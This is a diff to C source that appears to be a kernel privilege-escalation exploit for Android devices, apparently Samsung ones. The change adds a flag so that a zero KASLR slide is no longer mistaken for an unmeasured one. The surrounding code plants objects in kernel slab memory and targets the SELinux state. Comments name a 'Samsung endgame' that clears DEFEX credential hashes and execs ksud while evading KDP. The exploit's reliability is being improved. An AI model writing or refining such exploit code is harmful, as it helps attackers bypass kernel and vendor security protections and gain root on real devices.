@@ -753,6 +753,12 @@ static int g_timer_go_r = -1, g_timer_go_w = -1;
 static int g_cpu = CPU_TRIG;
 static unsigned long long g_base;
 static unsigned long long g_slide;
+/*
+ * A zero slide is a legitimate KASLR outcome (the device can boot at the
+ * static base); only an unmeasured slide is missing.  Checking !g_slide
+ * conflated the two and parked every run on a zero-slide boot.
+ */
+static int g_slide_known;
 static int g_held;
 static int g_fake_stage;
 /* Samsung endgame: DEFEX creds_hash clear + KDP-safe ksud exec. */
@@ -2102,7 +2108,10 @@ static unsigned long long calibrate_base(unsigned char *raw)
          * authoritative per write; this is only the pre-plant value.
          */
         if (site0)
+        {
             g_slide = site0 - STATIC_TIMER_SITE;
+            g_slide_known = 1;
+        }
         return best;
     }
 }
@@ -3292,6 +3301,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     }
     slab_pfn = pfn & ~((1ULL << SLAB_ORDER) - 1);
     g_slide = site0 - STATIC_TIMER_SITE;
+    g_slide_known = 1;
     if (g_selinux_target)
         target = SELINUX_STATE_STATIC + g_slide - 7;
 
@@ -4445,7 +4455,7 @@ int main(int argc, char **argv)
         if (!g_child_task)
             park_forever("child task not leaked");
         memset(&fc, 0, sizeof(fc));
-        if (!g_slide)
+        if (!g_slide_known)
             park_forever("no KASLR slide");
         if (g_samsung_stage)
         {
